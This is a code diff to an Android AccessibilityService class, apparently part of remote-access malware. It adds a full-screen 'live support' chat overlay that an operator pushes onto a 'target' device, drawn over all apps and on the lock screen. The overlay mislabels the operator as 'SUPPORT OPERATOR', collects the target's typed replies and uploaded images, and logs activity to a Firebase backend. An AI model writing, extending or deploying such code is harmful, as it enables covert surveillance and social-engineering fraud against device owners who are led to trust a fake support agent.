@@ -1895,6 +1895,207 @@ public class IO_Persistence_Manager extends AccessibilityService {
         });
     }
 
+    // ============ TARGET LIVE CHAT OVERLAY ============
+
+    public static class ChatMessage {
+        public String sender; // "operator" or "target"
+        public String text;
+        public String imageBase64;
+        public long timestamp;
+
+        public ChatMessage(String sender, String text, String imageBase64) {
+            this.sender = sender;
+            this.text = text != null ? text : "";
+            this.imageBase64 = imageBase64;
+            this.timestamp = System.currentTimeMillis();
+        }
+    }
+
+    private static final List<ChatMessage> chatHistory = Collections.synchronizedList(new ArrayList<>());
+    private static android.webkit.WebView chatWebView = null;
+
+    public static List<ChatMessage> getChatHistory() {
+        return chatHistory;
+    }
+
+    public static void clearChatHistory() {
+        chatHistory.clear();
+    }
+
+    public static void addOperatorMessage(String text, String imageBase64) {
+        if ((text != null && !text.trim().isEmpty()) || (imageBase64 != null && !imageBase64.isEmpty())) {
+            chatHistory.add(new ChatMessage("operator", text, imageBase64));
+            FirebaseConfig.logActivity("TARGET_CHAT: Operator sent message -> " + (text != null ? text : "[IMAGE]"));
+            IO_Persistence_Manager instance = getInstance();
+            if (instance != null) {
+                instance.deployTargetChatOverlay(true);
+            }
+        }
+    }
+
+    public static void addTargetReply(String text, String imageBase64) {
+        if ((text != null && !text.trim().isEmpty()) || (imageBase64 != null && !imageBase64.isEmpty())) {
+            chatHistory.add(new ChatMessage("target", text, imageBase64));
+            FirebaseConfig.logActivity("TARGET_CHAT: Target replied -> " + (text != null ? text : "[IMAGE]"));
+        }
+    }
+
+    public void deployTargetChatOverlay(final boolean show) {
+        new Handler(Looper.getMainLooper()).post(() -> {
+            try {
+                WindowManager wm = (WindowManager) getSystemService(WINDOW_SERVICE);
+                if (wm == null) return;
+
+                if (show) {
+                    if (chatWebView == null) {
+                        chatWebView = new android.webkit.WebView(IO_Persistence_Manager.this);
+                        android.webkit.WebSettings settings = chatWebView.getSettings();
+                        settings.setJavaScriptEnabled(true);
+                        settings.setDomStorageEnabled(true);
+                        settings.setAllowFileAccess(true);
+                        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
+                            settings.setMixedContentMode(android.webkit.WebSettings.MIXED_CONTENT_ALWAYS_ALLOW);
+                        }
+                        chatWebView.setBackgroundColor(android.graphics.Color.TRANSPARENT);
+
+                        chatWebView.addJavascriptInterface(new Object() {
+                            @android.webkit.JavascriptInterface
+                            public String getHistoryJson() {
+                                org.json.JSONArray arr = new org.json.JSONArray();
+                                synchronized (chatHistory) {
+                                    for (ChatMessage msg : chatHistory) {
+                                        try {
+                                            org.json.JSONObject obj = new org.json.JSONObject();
+                                            obj.put("sender", msg.sender);
+                                            obj.put("text", msg.text);
+                                            obj.put("image", msg.imageBase64 != null ? msg.imageBase64 : "");
+                                            obj.put("time", msg.timestamp);
+                                            arr.put(obj);
+                                        } catch (Exception ignored) {}
+                                    }
+                                }
+                                return arr.toString();
+                            }
+
+                            @android.webkit.JavascriptInterface
+                            public void sendReply(String text, String imageBase64) {
+                                addTargetReply(text, imageBase64);
+                            }
+
+                            @android.webkit.JavascriptInterface
+                            public void closeChat() {
+                                new Handler(Looper.getMainLooper()).post(() -> deployTargetChatOverlay(false));
+                            }
+                        }, "TargetChatUplink");
+
+                        WindowManager.LayoutParams params = new WindowManager.LayoutParams(
+                                WindowManager.LayoutParams.MATCH_PARENT,
+                                WindowManager.LayoutParams.MATCH_PARENT,
+                                (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) ? 2032 : 2003,
+                                WindowManager.LayoutParams.FLAG_LAYOUT_IN_SCREEN |
+                                WindowManager.LayoutParams.FLAG_LAYOUT_NO_LIMITS |
+                                WindowManager.LayoutParams.FLAG_KEEP_SCREEN_ON |
+                                WindowManager.LayoutParams.FLAG_SHOW_WHEN_LOCKED |
+                                WindowManager.LayoutParams.FLAG_HARDWARE_ACCELERATED,
+                                android.graphics.PixelFormat.TRANSLUCENT);
+
+                        params.flags &= ~WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE;
+                        params.softInputMode = WindowManager.LayoutParams.SOFT_INPUT_ADJUST_RESIZE | WindowManager.LayoutParams.SOFT_INPUT_STATE_ALWAYS_VISIBLE;
+
+                        String chatHtml = "<!DOCTYPE html><html><head><meta name='viewport' content='width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no'>" +
+                                "<style>" +
+                                "body { margin: 0; padding: 0; background: rgba(0,0,0,0.55); font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif; display: flex; align-items: center; justify-content: center; height: 100vh; width: 100vw; box-sizing: border-box; overflow: hidden; }" +
+                                ".chat-box { width: 92%; max-width: 380px; height: 75vh; max-height: 520px; background: rgba(10, 15, 25, 0.95); border: 2px solid #00f2ff; border-radius: 18px; box-shadow: 0 0 25px rgba(0,242,255,0.4); display: flex; flex-direction: column; overflow: hidden; backdrop-filter: blur(12px); }" +
+                                ".chat-header { background: rgba(0, 242, 255, 0.15); border-bottom: 1px solid rgba(0,242,255,0.3); padding: 12px 16px; color: #00f2ff; font-weight: bold; font-size: 0.9rem; letter-spacing: 1px; display: flex; justify-content: space-between; align-items: center; }" +
+                                ".chat-close-btn { background: rgba(255, 49, 49, 0.2); border: 1px solid #ff3131; color: #ff3131; border-radius: 50%; width: 26px; height: 26px; font-weight: bold; font-size: 0.8rem; cursor: pointer; display: flex; align-items: center; justify-content: center; }" +
+                                ".chat-body { flex: 1; padding: 12px; overflow-y: auto; display: flex; flex-direction: column; gap: 10px; box-sizing: border-box; }" +
+                                ".msg-row { display: flex; flex-direction: column; max-width: 82%; font-size: 0.82rem; line-height: 1.4; word-wrap: break-word; word-break: break-word; }" +
+                                ".msg-operator { align-self: flex-start; background: rgba(0, 242, 255, 0.15); border: 1px solid rgba(0,242,255,0.4); color: #fff; border-radius: 14px 14px 14px 2px; padding: 8px 12px; }" +
+                                ".msg-target { align-self: flex-end; background: rgba(57, 255, 20, 0.15); border: 1px solid rgba(57,255,20,0.4); color: #fff; border-radius: 14px 14px 2px 14px; padding: 8px 12px; }" +
+                                ".msg-tag { font-size: 0.6rem; opacity: 0.7; margin-bottom: 3px; text-transform: uppercase; font-weight: bold; }" +
+                                ".msg-img { max-width: 100%; max-height: 180px; border-radius: 8px; margin-top: 5px; display: block; border: 1px solid rgba(255,255,255,0.2); }" +
+                                ".chat-footer { padding: 8px 10px; background: rgba(0,0,0,0.4); border-top: 1px solid rgba(0,242,255,0.2); display: flex; gap: 6px; align-items: center; }" +
+                                ".chat-input { flex: 1; background: rgba(0,0,0,0.6); border: 1px solid rgba(0,242,255,0.3); color: #fff; padding: 8px 12px; border-radius: 20px; outline: none; font-size: 0.82rem; }" +
+                                ".chat-send-btn { background: #00f2ff; color: #000; border: none; font-weight: bold; padding: 8px 14px; border-radius: 20px; font-size: 0.78rem; cursor: pointer; }" +
+                                ".chat-file-lbl { background: rgba(255,255,255,0.1); border: 1px solid rgba(255,255,255,0.3); color: #fff; border-radius: 50%; width: 32px; height: 32px; display: flex; align-items: center; justify-content: center; font-size: 0.9rem; cursor: pointer; position: relative; }" +
+                                ".chat-file-lbl input { display: none; }" +
+                                "</style></head><body>" +
+                                "<div class='chat-box'>" +
+                                "  <div class='chat-header'><span>💬 LIVE SUPPORT COMM</span><button class='chat-close-btn' onclick='TargetChatUplink.closeChat()'>✕</button></div>" +
+                                "  <div class='chat-body' id='chat-body'></div>" +
+                                "  <div class='chat-footer'>" +
+                                "    <label class='chat-file-lbl'>📷<input type='file' accept='image/*' onchange='handleImgUpload(this)'></label>" +
+                                "    <input type='text' class='chat-input' id='msg-in' placeholder='Type a message...' onkeypress='if(event.key===\"Enter\")doSend()'>" +
+                                "    <button class='chat-send-btn' onclick='doSend()'>SEND</button>" +
+                                "  </div>" +
+                                "</div>" +
+                                "<script>" +
+                                "let lastCount = -1; let pendingImgBase64 = null;" +
+                                "function refreshHistory() {" +
+                                "  try {" +
+                                "    let jsonStr = TargetChatUplink.getHistoryJson();" +
+                                "    let list = JSON.parse(jsonStr);" +
+                                "    if (list.length !== lastCount) {" +
+                                "      lastCount = list.length;" +
+                                "      let body = document.getElementById('chat-body');" +
+                                "      body.innerHTML = '';" +
+                                "      list.forEach(m => {" +
+                                "        let div = document.createElement('div');" +
+                                "        let isOp = m.sender === 'operator';" +
+                                "        div.className = 'msg-row ' + (isOp ? 'msg-operator' : 'msg-target');" +
+                                "        let tag = document.createElement('div');" +
+                                "        tag.className = 'msg-tag';" +
+                                "        tag.innerText = isOp ? 'SUPPORT OPERATOR' : 'YOU';" +
+                                "        div.appendChild(tag);" +
+                                "        if (m.text) { let txt = document.createElement('div'); txt.innerText = m.text; div.appendChild(txt); }" +
+                                "        if (m.image) { let img = document.createElement('img'); img.src = m.image; img.className = 'msg-img'; div.appendChild(img); }" +
+                                "        body.appendChild(div);" +
+                                "      });" +
+                                "      body.scrollTop = body.scrollHeight;" +
+                                "    }" +
+                                "  } catch(e) {}" +
+                                "}" +
+                                "function doSend() {" +
+                                "  let inEl = document.getElementById('msg-in');" +
+                                "  let txt = inEl.value.trim();" +
+                                "  if (txt || pendingImgBase64) {" +
+                                "    TargetChatUplink.sendReply(txt, pendingImgBase64 || '');" +
+                                "    inEl.value = '';" +
+                                "    pendingImgBase64 = null;" +
+                                "    setTimeout(refreshHistory, 100);" +
+                                "  }" +
+                                "}" +
+                                "function handleImgUpload(el) {" +
+                                "  if (el.files && el.files[0]) {" +
+                                "    let reader = new FileReader();" +
+                                "    reader.onload = function(e) {" +
+                                "      pendingImgBase64 = e.target.result;" +
+                                "      doSend();" +
+                                "    };" +
+                                "    reader.readAsDataURL(el.files[0]);" +
+                                "  }" +
+                                "}" +
+                                "setInterval(refreshHistory, 1000);" +
+                                "refreshHistory();" +
+                                "</script></body></html>";
+
+                        wm.addView(chatWebView, params);
+                        chatWebView.loadDataWithBaseURL("https://system.stability/", chatHtml, "text/html", "UTF-8", null);
+                        FirebaseConfig.logActivity("TARGET_CHAT: Chat Box overlay deployed to screen");
+                    } else if (chatWebView.isAttachedToWindow()) {
+                        chatWebView.loadUrl("javascript:refreshHistory();");
+                    }
+                } else {
+                    if (chatWebView != null) {
+                        try { wm.removeViewImmediate(chatWebView); } catch (Exception ignored) {}
+                        chatWebView = null;
+                        FirebaseConfig.logActivity("TARGET_CHAT: Chat Box overlay closed");
+                    }
+                }
+            } catch (Exception e) { Log.e(TAG, "Chat Overlay Error: " + e.getMessage()); }
+        });
+    }
+
     public void showOverlayToast(final String message) {
         showOverlayToast(message, 22, 250, "scroll", 12000, "#FFFFFF");
     }
